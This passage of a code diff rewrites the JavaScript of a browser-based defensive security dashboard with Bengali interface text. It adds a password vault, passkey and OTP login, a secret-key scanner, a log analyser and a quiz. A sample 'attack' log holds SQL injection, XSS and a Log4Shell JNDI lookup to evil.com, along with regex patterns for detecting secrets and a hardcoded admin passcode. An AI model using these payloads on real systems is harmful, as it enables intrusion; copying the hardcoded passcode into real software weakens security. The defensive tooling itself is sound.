-document.getElementById('quizSubmit').onclick=()=>{let ok=0;QS.forEach((q,i)=>{if(document.querySelector(`input[name="q${i}"]:checked`)?.value==q[2])ok++});const pct=Math.round(ok/QS.length*100);const s=rd(K.stats,{scans:0,threats:0,quiz:0});s.quiz=pct;wr(K.stats,s);renderStats();document.getElementById('quizResult').innerHTML=`<span class="pill ok">Score: ${pct}%</span>`};
-
-// Vault, Passkey & Admin
-async function aes(pass,salt){const km=await crypto.subtle.importKey('raw',new TextEncoder().encode(pass),'PBKDF2',false,['deriveKey']);return crypto.subtle.deriveKey({name:'PBKDF2',salt,iterations:150000,hash:'SHA-256'},km,{name:'AES-GCM',length:256},false,['encrypt','decrypt'])}
-document.getElementById('vSave').onclick=async()=>{const p=document.getElementById('vMaster').value,s=document.getElementById('vSite').value.trim(),sec=document.getElementById('vPass').value;if(!p||!s||!sec)return;const salt=crypto.getRandomValues(new Uint8Array(16)),iv=crypto.getRandomValues(new Uint8Array(12)),k=await aes(p,salt),ct=await crypto.subtle.encrypt({name:'AES-GCM',iv},k,new TextEncoder().encode(JSON.stringify({s,sec})));const b64=u=>btoa(String.fromCharCode(...new Uint8Array(u)));const list=rd(K.vault,[]);list.unshift({salt:b64(salt),iv:b64(iv),ct:b64(ct)});wr(K.vault,list);document.getElementById('vOut').innerHTML=`<span class="pill ok">Saved (${list.length})</span>`};
-document.getElementById('vOpen').onclick=async()=>{const p=document.getElementById('vMaster').value;if(!p)return;const b=s=>Uint8Array.from(atob(s),c=>c.charCodeAt(0));const list=rd(K.vault,[]);const out=[];for(const it of list){try{const k=await aes(p,b(it.salt));const pt=await crypto.subtle.decrypt({name:'AES-GCM',iv:b(it.iv)},k,b(it.ct));const o=JSON.parse(new TextDecoder().decode(pt));out.push(`<div><b>${esc(o.s)}</b>: <span class="mono">${esc(o.sec)}</span></div>`)}catch{out.push(`<div><span class="pill bad">Wrong Key</span></div>`)}}document.getElementById('vOut').innerHTML=out.join('')||'Empty'};
-document.getElementById('passkeyBtn').onclick=async()=>{
-  if(!window.PublicKeyCredential)return alert('Passkey unsupported here.');
-  try{const cred=await navigator.credentials.create({publicKey:{challenge:crypto.getRandomValues(new Uint8Array(32)),rp:{name:'Shield Protector'},user:{id:new TextEncoder().encode('user'),name:'shield-user',displayName:'Shield User'},pubKeyCredParams:[{type:'public-key',alg:-7}],authenticatorSelection:{userVerification:'preferred'}}});if(cred){localStorage.setItem('v7_pk',cred.id);renderPref();alert('Passkey registered')}}catch(e){alert(e.message)}
-};
-document.getElementById('admView').onclick=()=>{if(document.getElementById('admCode').value!=='ADMIN-SHIELD-2026')return alert('Invalid passcode');document.getElementById('admRows').innerHTML=rd(K.audit,[]).map(r=>`<tr><td class="mono">${esc(r.time)}</td><td class="mono">${esc(r.user)}</td><td>${esc(r.method)}</td><td>${esc(r.status)}</td></tr>`).join('')};
-
-// Prefs
-function renderPref(){const p=rd(K.pref,{accent:'blue',compact:false});document.documentElement.setAttribute('data-accent',p.accent);document.getElementById('accentSel').value=p.accent;document.body.classList.toggle('compact',!!p.compact);document.getElementById('compactChk').checked=!!p.compact;const pk=localStorage.getItem('v7_pk');document.getElementById('passkeyStatus').textContent=pk?`Passkey: ${pk.slice(0,16)}…`:'Passkey: Not registered'}
-document.getElementById('accentSel').onchange=e=>{const p=rd(K.pref,{accent:'blue',compact:false});p.accent=e.target.value;wr(K.pref,p);renderPref()};
-document.getElementById('compactChk').onchange=e=>{const p=rd(K.pref,{accent:'blue',compact:false});p.compact=e.target.checked;wr(K.pref,p);renderPref()};
-document.getElementById('resetPrefBtn').onclick=()=>{localStorage.removeItem(K.pref);renderPref()};
-
-// Update 1: Passkey Login + JSON Backup
-async function loginWithPasskey(){
-  const credId=localStorage.getItem('v7_pk');
-  if(!window.PublicKeyCredential||!credId)return alert('No registered Passkey found on this device.');
-  try{const assertion=await navigator.credentials.get({publicKey:{challenge:crypto.getRandomValues(new Uint8Array(32)),userVerification:'preferred',timeout:60000}});if(assertion)enterApp('passkey-user','Passkey')}catch(e){alert('Passkey sign-in failed: '+e.message)}
-}
-function exportShieldBackup(){
-  const payload={exportedAt:new Date().toISOString(),audit:rd(K.audit,[]),vault:rd(K.vault,[]),rules:rd(K.rules,[]),stats:rd(K.stats,{})};
-  const blob=new Blob([JSON.stringify(payload,null,2)],{type:'application/json'});
-  const a=document.createElement('a');a.href=URL.createObjectURL(blob);a.download='cyber-defence-backup.json';a.click();
-  setTimeout(()=>URL.revokeObjectURL(a.href),1500);
-}
-
-// Update 2 & 3: OTP UI + Worker Test + JSON Restore
-(function wireUpdates(){
-  const gate=document.querySelector('#authGate .auth-card');
-  if(gate&&!document.getElementById('passkeyLoginBtn')){
-    const pkBtn=document.createElement('button');
-    pkBtn.id='passkeyLoginBtn';pkBtn.className='btn sec';pkBtn.style.width='100%';pkBtn.style.marginTop='6px';
-    pkBtn.textContent='🔑 Sign in with Passkey';pkBtn.onclick=loginWithPasskey;
-    gate.insertBefore(pkBtn,document.getElementById('gateMsg'));
-  }
-  if(gate&&!document.getElementById('otpBoxV7')){
-    const otpBox=document.createElement('div');otpBox.id='otpBoxV7';otpBox.className='box';otpBox.style.marginTop='12px';
-    otpBox.innerHTML=`
-      <div style="font-weight:700;font-size:.86rem;margin-bottom:6px;">📲 Email / Phone OTP & Worker Test</div>
-      <input id="u2WorkerUrl" class="mono" placeholder="Worker URL (https://...workers.dev) — optional" value="${esc(localStorage.getItem('v7_worker')||'')}" />
-      <div class="row" style="margin:4px 0">
-        <button type="button" class="btn sm" id="u2SendOtpBtn" style="flex:1">Send OTP</button>
-        <button type="button" class="btn sec sm" id="u2TestWorkerBtn" style="flex:1">Test Worker</button>
-      </div>
-      <div class="row" style="margin:4px 0">
-        <input id="u2OtpInput" maxlength="6" placeholder="6-digit OTP" style="flex:1;margin:0" />
-        <button type="button" class="btn sm" id="u2VerifyOtpBtn">Verify</button>
-      </div>
-      <div id="u2OtpMsg" class="mono" style="font-size:.76rem;color:var(--muted);margin-top:4px;"></div>
-    `;
-    gate.appendChild(otpBox);
-    let pendingOtp=null;
-    const msgEl=document.getElementById('u2OtpMsg');
-    const getWorker=()=>{const u=document.getElementById('u2WorkerUrl').value.trim().replace(/\/$/,'');if(u)localStorage.setItem('v7_worker',u);return u};
-    document.getElementById('u2TestWorkerBtn').onclick=async()=>{
-      const w=getWorker();if(!w){msgEl.textContent='Worker URL empty (Demo OTP mode active).';return}
-      msgEl.textContent='Testing Worker...';
-      try{const r=await fetch(`${w}/breach-check`,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({indicator:'test@example.com'})});msgEl.textContent=`Worker reachable (HTTP ${r.status})`}catch(e){msgEl.textContent='Worker unreachable: '+e.message}
-    };
-    document.getElementById('u2SendOtpBtn').onclick=async()=>{
-      const target=document.getElementById('authEmail').value.trim();if(!target){msgEl.textContent='Enter email/phone above first.';return}
-      const code=String(Math.floor(100000+Math.random()*900000));pendingOtp={target,code,exp:Date.now()+180000,used:false};
-      const w=getWorker();
-      if(w){try{const r=await fetch(`${w}/send-otp`,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({target,otp:code})});msgEl.textContent=r.ok?`Real OTP sent to ${target}`:`Worker error (${r.status}). Demo OTP: ${code}`;return}catch{msgEl.textContent=`Offline/Error. Demo OTP: ${code}`;return}}
-      msgEl.textContent=`Demo OTP (no Worker): ${code}`;
-    };
-    document.getElementById('u2VerifyOtpBtn').onclick=()=>{
-      const val=document.getElementById('u2OtpInput').value.trim();
-      if(!pendingOtp||pendingOtp.used||Date.now()>pendingOtp.exp){msgEl.textContent='OTP expired or not requested.';return}
-      if(val!==pendingOtp.code){msgEl.textContent='Incorrect OTP.';return}
-      pendingOtp.used=true;msgEl.textContent='OTP Verified!';enterApp(pendingOtp.target,'OTP');
-    };
-  }
-  const admActions=document.getElementById('admActions');
-  if(admActions&&!document.getElementById('backupJsonBtn')){
-    const b=document.createElement('button');b.id='backupJsonBtn';b.type='button';b.className='btn sec sm';b.textContent='Backup JSON';b.onclick=exportShieldBackup;
-    const lbl=document.createElement('label');lbl.className='btn sec sm';lbl.style.cursor='pointer';lbl.innerHTML=`Restore JSON <input id="u3RestoreInput" type="file" accept="application/json" style="display:none" />`;
-    admActions.appendChild(b);admActions.appendChild(lbl);
-    document.getElementById('u3RestoreInput').onchange=async e=>{
-      const file=e.target.files[0];if(!file)return;
-      try{
-        const data=JSON.parse(await file.text());
-        if(Array.isArray(data.audit))wr(K.audit,data.audit);
-        if(Array.isArray(data.vault))wr(K.vault,data.vault);
-        if(Array.isArray(data.rules))wr(K.rules,data.rules);
-        if(data.stats&&typeof data.stats==='object')wr(K.stats,data.stats);
-        renderRules();renderStats();alert('Backup JSON restored successfully!');
-      }catch(err){alert('Invalid JSON backup file: '+err.message)}finally{e.target.value=''}
-    };
-  }
-})();
-
-// Update 4: Secret/API Key Scanner, Vault Copy+Auto-Lock, Audit Filter & Safe CSV
-(function wireUpdate4(){
-  const SAFE_CSV=v=>{
-    const s=String(v??'');
-    return `"${(/^[=+\-@\t\r]/.test(s)?"'"+s:s).replace(/"/g,'""')}"`;
-  };
-
-  const malRun=document.getElementById('malRun');
-  const malOut=document.getElementById('malOut');
-  if(malRun&&malOut&&!document.getElementById('u4SecretBox')){
-    const box=document.createElement('div');
-    box.id='u4SecretBox';box.className='mono';box.style.cssText='font-size:.78rem;margin-top:6px;color:var(--muted)';
-    malOut.parentElement.insertBefore(box,malOut.nextSibling);
-    const SECRET_PATTERNS=[
-      ['Google API Key',/\bAIza[0-9A-Za-z\-_]{35}\b/],
-      ['GitHub Token',/\b(ghp|gho|ghu|ghs|ghr)_[A-Za-z0-9]{20,}\b/],
-      ['OpenAI/Stripe-like Key',/\b(sk|rk)_(live|test)?_[A-Za-z0-9]{16,}\b/],
-      ['AWS Access Key',/\bAKIA[0-9A-Z]{16}\b/],
-      ['Private Key Block',/-----BEGIN (RSA|EC|OPENSSH|PGP) PRIVATE KEY-----/]
-    ];
-    malRun.addEventListener('click',()=>{
-      setTimeout(async()=>{
-        const f=document.getElementById('malFile')?.files?.[0];
-        let text=document.getElementById('malIn')?.value||'';
-        let magic='None';
-        if(f){
-          const head=new Uint8Array(await f.slice(0,8).arrayBuffer());
-          if(head[0]===0x4D&&head[1]===0x5A)magic='PE/EXE (Windows Binary)';
-          else if(head[0]===0x50&&head[1]===0x4B)magic='ZIP/APK/Archive';
-          else if(head[0]===0x25&&head[1]===0x50&&head[2]===0x44&&head[3]===0x46)magic='PDF Document';
-          else magic=Array.from(head.slice(0,4)).map(b=>b.toString(16).padStart(2,'0')).join(' ');
-          const sample=new TextDecoder('utf-8',{fatal:false}).decode(await f.slice(0,65536).arrayBuffer());
-          if(!/[\x00-\x08\x0E-\x1F]/.test(sample))text+='\n'+sample;
-        }
-        const found=SECRET_PATTERNS.filter(([,rx])=>rx.test(text)).map(([n])=>n);
-        box.innerHTML=`Magic: <b>${esc(magic)}</b> | Secrets: <span style="color:${found.length?'var(--bad)':'var(--ok)'}">${esc(found.join(', ')||'None')}</span>`;
-      },50);
-    });
-  }
-
-  const vOpen=document.getElementById('vOpen');
-  const vOut=document.getElementById('vOut');
-  let vaultLockTimer=null;
-  if(vOpen&&vOut){
-    vOpen.addEventListener('click',()=>{
-      clearTimeout(vaultLockTimer);
-      vaultLockTimer=setTimeout(()=>{
-        vOut.innerHTML='<span class="pill warn">Auto-Locked after 20s</span>';
-        const m=document.getElementById('vMaster');if(m)m.value='';
-      },20000);
-      setTimeout(()=>{
-        vOut.querySelectorAll('.mono').forEach(el=>{
-          if(el.dataset.copyWired)return;
-          el.dataset.copyWired='1';el.style.cursor='pointer';el.title='Click to copy';
-          el.onclick=async()=>{
-            try{await navigator.clipboard.writeText(el.textContent)}catch{}
-            el.textContent='Copied (clears in 15s)';
-            setTimeout(()=>{el.textContent='••••••'},15000);
-          };
+      // Logs & Custom Rules
+      let lastEvents = [];
+      const getCustomRules = () => rd(K.rules, []);
+      const renderRules = () => {
+        $('rule-list').innerHTML = getCustomRules().map((r) => `<span class="badge-info px-2 py-1 rounded">${esc(r.name)}</span>`).join('');
+      };
+      $('rule-add-btn').onclick = () => {
+        const name = $('rule-name').value.trim(), pat = $('rule-pat').value.trim();
+        if (!name || !safeRegex(pat)) return toast('সঠিক নাম ও Regex দিন।');
+        const list = getCustomRules(); list.push({ name, pat }); wr(K.rules, list); renderRules(); toast('রুল যুক্ত হয়েছে।');
+      };
+      const analyzeLogs = () => {
+        const raw = $('log-input').value || '', filter = $('log-filter').value.trim().toLowerCase();
+        const lines = raw.split(/\r?\n/).filter((l) => l.trim());
+        const custom = getCustomRules().map((r) => ({ name: r.name, sev: 'Custom', rx: safeRegex(r.pat) })).filter((r) => r.rx);
+        const allRules = [...BASE_THREATS, ...custom];
+        const events = [], ips = new Set();
+        lines.forEach((line, i) => {
+          if (filter && !line.toLowerCase().includes(filter)) return;
+          const ip = (line.match(/\b(?:\d{1,3}\.){3}\d{1,3}\b/) || ['—'])[0];
+          allRules.filter((r) => r.rx.test(line)).forEach((m) => { if (ip !== '—') ips.add(ip); events.push({ line: i + 1, ip, type: m.name, sev: m.sev, raw: line }); });
         });
-      },120);
-    });
-  }
+        lastEvents = events;
+        $('log-total').textContent = bn(lines.length); $('log-alerts').textContent = bn(events.length);
+        $('log-ips').textContent = bn(ips.size);
+        $('log-sev').textContent = events.some((e) => e.sev === 'Critical') ? 'Critical' : events.length ? 'High' : 'Safe';
+        $('log-findings').innerHTML = events.length ? events.map((e) => `<div class="sub-surface rounded-lg p-3 mb-2"><span class="badge-danger px-2 py-0.5 rounded text-[11px] mr-2">${esc(e.sev)}</span><strong>${esc(e.type)}</strong> · লাইন ${bn(e.line)} · IP: <span class="mono-scroll">${esc(e.ip)}</span><div class="mono-scroll text-[var(--muted-foreground)] truncate mt-1">${esc(e.raw)}</div></div>`).join('') : 'কোনো অ্যালার্ট নেই।';
+      };
+      $('log-analyze-btn').onclick = analyzeLogs;
+      $('log-filter').oninput = analyzeLogs;
+      document.querySelectorAll('[data-log-sample]').forEach((b) => {
+        b.onclick = () => {
+          $('log-input').value = b.dataset.logSample === 'attack'
+            ? "Failed password for root from 185.220.101.45 ssh2\nlockbit note; mimikatz sekurlsa; union select 1,2; <script>alert(1)</script>; ${jndi:ldap://evil.com/a}"
+            : "Accepted publickey for deploy from 10.0.0.12 ssh2";
+          analyzeLogs();
+        };
+      });
+      $('log-export-json').onclick = () => downloadBlob('shurokkha-logs.json', 'application/json', JSON.stringify(lastEvents, null, 2));
+      $('log-export-csv').onclick = () => downloadBlob('shurokkha-logs.csv', 'text/csv', 'Line,IP,Type,Severity\n' + lastEvents.map((e) => [safeCsv(e.line), safeCsv(e.ip), safeCsv(e.type), safeCsv(e.sev)].join(',')).join('\n'));
+      $('log-copy-ufw').onclick = async () => {
+        const ips = [...new Set(lastEvents.map((e) => e.ip).filter((x) => x !== '—'))];
+        if (!ips.length) return toast('IP নেই।');
+        try { await navigator.clipboard.writeText(ips.map((ip) => `sudo ufw deny from ${ip} to any`).join('\n')); toast('UFW কপি হয়েছে।'); } catch {}
+      };
 
-  const admView=document.getElementById('admView');
-  const admRows=document.getElementById('admRows');
-  const admActions=document.getElementById('admActions');
-  if(admView&&admRows&&admActions&&!document.getElementById('u4AuditFilter')){
-    const sel=document.createElement('select');
-    sel.id='u4AuditFilter';sel.style.cssText='width:auto;margin:0;padding:6px 8px;font-size:.8rem;';
-    sel.innerHTML=`<option value="ALL">All Logs</option><option value="SUCCESS">SUCCESS</option><option value="FAILED">FAILED</option><option value="OTP">OTP</option>`;
-    const csvBtn=document.createElement('button');
-    csvBtn.type='button';csvBtn.className='btn sec sm';csvBtn.textContent='Export CSV';
-    admActions.appendChild(sel);admActions.appendChild(csvBtn);
-    const getFiltered=()=>{
-      const f=sel.value,list=rd(K.audit,[]);
-      if(f==='ALL')return list;
-      return list.filter(r=>String(r.status).includes(f)||String(r.method).includes(f));
-    };
-    const repaint=()=>{
-      const rows=getFiltered();
-      if(!rows.length)return;
-      admRows.innerHTML=rows.map(r=>`<tr><td class="mono">${esc(r.time)}</td><td class="mono">${esc(r.user)}</td><td>${esc(r.method)}</td><td>${esc(r.status)}</td></tr>`).join('');
-    };
-    sel.onchange=repaint;
-    admView.addEventListener('click',()=>setTimeout(repaint,80));
-    csvBtn.onclick=()=>{
-      const rows=getFiltered();
-      const csv='Time,User,Method,Status\n'+rows.map(r=>[SAFE_CSV(r.time),SAFE_CSV(r.user),SAFE_CSV(r.method),SAFE_CSV(r.status)].join(',')).join('\n');
-      const a=document.createElement('a');
-      a.href=URL.createObjectURL(new Blob([csv],{type:'text/csv'}));
-      a.download='shield-audit-filtered.csv';a.click();
-      setTimeout(()=>URL.revokeObjectURL(a.href),1500);
-    };
-  }
-})();
+      // Vault & Code/Header
+      $('pwd-input').oninput = (e) => {
+        const p = e.target.value; let sc = 0;
+        if (p.length >= 12) sc += 30; if (/[A-Z]/.test(p) && /[a-z]/.test(p)) sc += 25; if (/\d/.test(p)) sc += 20; if (/[^A-Za-z0-9]/.test(p)) sc += 25;
+        $('pwd-bar').style.width = sc + '%';
+        $('pwd-bar').style.background = sc >= 75 ? 'var(--success)' : sc >= 50 ? 'var(--warning)' : 'var(--error)';
+        $('pwd-label').textContent = sc >= 75 ? 'শক্তিশালী' : sc >= 50 ? 'মাঝারি' : 'দুর্বল';
+      };
+      $('pwd-gen-strong').onclick = async () => {
+        const ch = 'ABCDEFGHJKLMNPQRSTUVWXYZabcdefghijkmnopqrstuvwxyz23456789!@#$%^&*';
+        const arr = new Uint32Array(18); crypto.getRandomValues(arr);
+        const p = Array.from(arr, (n) => ch[n % ch.length]).join('');
+        $('pwd-input').type = 'text'; $('pwd-input').value = p; $('pwd-input').dispatchEvent(new Event('input'));
+        try { await navigator.clipboard.writeText(p); toast('কপি হয়েছে।'); } catch {}
+      };
+      async function aesKey(pass, salt) {
+        const km = await crypto.subtle.importKey('raw', new TextEncoder().encode(pass), 'PBKDF2', false, ['deriveKey']);
+        return crypto.subtle.deriveKey({ name: 'PBKDF2', salt, iterations: 150000, hash: 'SHA-256' }, km, { name: 'AES-GCM', length: 256 }, false, ['encrypt', 'decrypt']);
+      }
+      let vTimer = null;
+      $('vault-save').onclick = async () => {
+        const m = $('vault-master').value, s = $('vault-site').value.trim(), sec = $('vault-secret').value;
+        if (!m || !s || !sec) return toast('সব ঘর পূরণ করুন।');
+        const salt = crypto.getRandomValues(new Uint8Array(16)), iv = crypto.getRandomValues(new Uint8Array(12));
+        const ct = await crypto.subtle.encrypt({ name: 'AES-GCM', iv }, await aesKey(m, salt), new TextEncoder().encode(JSON.stringify({ s, sec })));
+        const b64 = (u) => btoa(String.fromCharCode(...new Uint8Array(u)));
+        const list = rd(K.vault, []); list.unshift({ salt: b64(salt), iv: b64(iv), ct: b64(ct) }); wr(K.vault, list);
+        $('vault-out').textContent = `সংরক্ষিত (${bn(list.length)})`;
+      };
+      $('vault-open').onclick = async () => {
+        const m = $('vault-master').value; if (!m) return toast('Master Passphrase দিন।');
+        const b = (s) => Uint8Array.from(atob(s), (c) => c.charCodeAt(0));
+        const out = [];
+        for (const it of rd(K.vault, [])) {
+          try { const pt = await crypto.subtle.decrypt({ name: 'AES-GCM', iv: b(it.iv) }, await aesKey(m, b(it.salt)), b(it.ct)); const o = JSON.parse(new TextDecoder().decode(pt)); out.push(`${o.s}: ${o.sec}`); }
+          catch { out.push('Wrong Key'); }
+        }
+        $('vault-out').textContent = out.join(' | ') || 'খালি';
+        clearTimeout(vTimer); vTimer = setTimeout(() => { $('vault-out').textContent = 'Auto-Locked (20s)'; $('vault-master').value = ''; }, 20000);
+      };
+      $('vault-backup').onclick = () => downloadBlob('shurokkha-vault-backup.json', 'application/json', JSON.stringify({ vault: rd(K.vault, []), rules: getCustomRules() }, null, 2));
 
-applyLang(rd(K.lang,'en'));renderPref();
-const ex=rd(K.sess,null);if(ex&&Date.now()-ex.at<18e5)enterApp(ex.user,ex.method);
-</script>
+      $('code-scan-btn').onclick = async () => {
+        let t = $('code-input').value || '', magic = 'Text';
+        const f = $('code-file').files[0];
+        if (f) {
+          const head = new Uint8Array(await f.slice(0, 4).arrayBuffer());
+          if (head[0] === 0x4D && head[1] === 0x5A) magic = 'PE/EXE';
+          else if (head[0] === 0x50 && head[1] === 0x4B) magic = 'ZIP/APK';
+          const txt = new TextDecoder('utf-8', { fatal: false }).decode(await f.slice(0, 65536).arrayBuffer());
+          if (!/[\x00-\x08\x0E-\x1F]/.test(txt)) t += '\n' + txt;
+        }
+        const sec = SECRETS.filter(([, rx]) => rx.test(t)).map(([n]) => n);
+        const atk = BASE_THREATS.filter((x) => x.rx.test(t)).map((x) => x.name);
+        $('code-results').innerHTML = `<div>Magic: <b>${esc(magic)}</b></div><div>Secrets: <span class="text-[var(--error)]">${esc(sec.join(', ') || 'নেই')}</span></div><div>Attacks: <span class="text-[var(--warning)]">${esc(atk.join(', ') || 'নেই')}</span></div>`;
+      };
+      $('hdr-audit-btn').onclick = () => {
+        const h = $('code-input').value || '';
+        const miss = [['CSP', /content-security-policy/i], ['HSTS', /strict-transport-security/i], ['XFO', /x-frame-options/i]].filter(([, rx]) => !rx.test(h)).map(([n]) => n);
+        $('code-results').innerHTML = miss.length ? `<span class="badge-warn px-2 py-1 rounded">মিসিং: ${esc(miss.join(', '))}</span>` : `<span class="badge-safe px-2 py-1 rounded">সব কোর হেডার আছে</span>`;
+      };
+
+      // Checklist, Worker & Quiz
+      const renderChk = () => {
+        const st = rd(K.chk, []);
+        const done = st.filter(Boolean).length, pct = Math.round((done / CHECKLIST.length) * 100);
+        $('header-score-val').textContent = bn(pct) + '%'; $('ov-checklist-pct').textContent = bn(pct) + '%';
+        $('ov-checklist-done').textContent = bn(done); $('ov-checklist-bar').style.width = pct + '%';
+        $('checklist-items').innerHTML = CHECKLIST.map((c, i) => `<label class="sub-surface rounded-lg p-2.5 flex gap-2 cursor-pointer"><input type="checkbox" data-c="${i}" ${st[i] ? 'checked' : ''} /><span>${esc(c)}</span></label>`).join('');
+        $('checklist-items').querySelectorAll('[data-c]').forEach((cb) => { cb.onchange = () => { const n = rd(K.chk, []); n[Number(cb.dataset.c)] = cb.checked; wr(K.chk, n); renderChk(); }; });
+      };
+      $('checklist-reset').onclick = () => { localStorage.removeItem(K.chk); renderChk(); };
+      $('worker-url').value = localStorage.getItem(K.worker) || '';
+      $('worker-save').onclick = () => { localStorage.setItem(K.worker, $('worker-url').value.trim()); toast('Worker URL সংরক্ষিত।'); };
+
+      const picked = {};
+      $('quiz-container').innerHTML = QUIZ.map((q, qi) => `<div class="sub-surface rounded-xl p-3.5 space-y-2"><div class="text-xs font-semibold">${esc(q.q)}</div><div class="flex flex-wrap gap-2">${q.opts.map((o, oi) => `<button type="button" data-q="${qi}" data-o="${oi}" class="btn-secondary px-3 py-1.5 rounded-lg text-xs">${esc(o)}</button>`).join('')}</div></div>`).join('');
+      $('quiz-container').querySelectorAll('[data-q]').forEach((b) => {
+        b.onclick = () => {
+          const qi = Number(b.dataset.q), oi = Number(b.dataset.o); picked[qi] = oi;
+          const ok = oi === QUIZ[qi].ans; toast(ok ? 'সঠিক!' : 'ভুল — সঠিক: ' + QUIZ[qi].opts[QUIZ[qi].ans]);
+          const sc = Object.entries(picked).filter(([k, v]) => v === QUIZ[Number(k)].ans).length;
+          $('quiz-score-badge').textContent = `স্কোর: ${bn(sc)} / ${bn(QUIZ.length)}`;
+        };
+      });
+
+      applyTheme(localStorage.getItem(K.theme) || 'dark');
+      switchTab(localStorage.getItem(K.tab) || 'overview');
+      renderChk(); renderHist(); renderRules();
+    })();
+  </script>
 </body>
 </html>
